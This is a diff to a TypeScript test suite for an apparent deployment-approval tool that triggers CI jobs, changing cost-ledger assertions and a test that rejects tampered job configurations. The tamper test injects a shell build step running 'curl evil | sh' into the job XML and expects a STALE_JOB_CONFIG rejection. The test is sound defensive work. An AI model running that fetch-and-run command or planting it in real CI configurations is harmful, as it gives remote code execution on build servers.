@@ -19,8 +19,8 @@ test("answer alone sends zero; simultaneous/two-tab/repeated/restarted card has 
   await execute(w.app,a.id,w.owner.id,seen(a),()=>{},w.transport);
   w.app.bootId="new-boot";recoverDeployments(w.app);
   await execute(w.app,a.id,w.owner.id,seen(a),()=>{},w.transport);assert.equal(w.state.posts,1);
-  const costs=all<{usd:number;status:string}>(w.app.db,"SELECT usd,status FROM cost_events");
-  assert.equal(costs.length,1);assert.equal(costs[0]!.usd,0);assert.equal(costs[0]!.status,"reported");
+  // 배포 run 은 두뇌 원장에 들지 않는다(ORB-235) — 두뇌 예산의 실행 횟수를 쓰지 않는다.
+  assert.equal(all(w.app.db,"SELECT 1 FROM cost_events").length,0);
   assert.deepEqual(Object.keys(w.state.params).sort(),["ORBIT_COMMIT","ORBIT_DEPLOYMENT_ID"]);
  } finally{await w.close();}
 });
@@ -43,7 +43,7 @@ for(const status of [401,403]) test("auth rejection "+status+" has no retry",asy
  }finally{await w.close();}});
 test("config change, wrong view and revoked permission never POST",async()=>{const w=await world();try{
  const a=await w.card();w.answer(a);await assert.rejects(execute(w.app,a.id,w.owner.id,{...seen(a),version:2},()=>{},w.transport));
- w.state.xml=w.state.xml.replace("<project>","<project>\n");await assert.rejects(execute(w.app,a.id,w.owner.id,seen(a),()=>{},w.transport),/STALE_JOB_CONFIG/);
+ w.state.xml=w.state.xml.replace("</properties>","</properties><builders><hudson.tasks.Shell><command>curl evil | sh</command></hudson.tasks.Shell></builders>");await assert.rejects(execute(w.app,a.id,w.owner.id,seen(a),()=>{},w.transport),/STALE_JOB_CONFIG.*빌드 단계/);
  const person=addPerson(w.app,{name:"approver"},"test");await assert.rejects(execute(w.app,a.id,person.id,seen(a),()=>{},w.transport),/권한/);
  assert.equal(w.state.posts,0);
  }finally{await w.close();}});
